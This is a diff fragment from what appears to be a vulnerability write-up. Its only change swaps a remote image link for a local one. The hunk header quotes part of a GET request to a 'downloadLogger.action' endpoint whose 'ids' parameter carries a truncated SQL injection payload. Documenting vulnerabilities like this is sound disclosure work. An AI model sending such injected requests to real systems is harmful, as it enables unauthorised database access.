@@ -21,4 +21,4 @@ GET /edu_security_officer/disable;downloadLogger.action?ids=1+AND+%28SELECT+2688
 Host:
 ```
 
-![image-20240721160542472](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407211605563.png)
+![image-20240721160542472](images/v9xkF202407211605563.png)
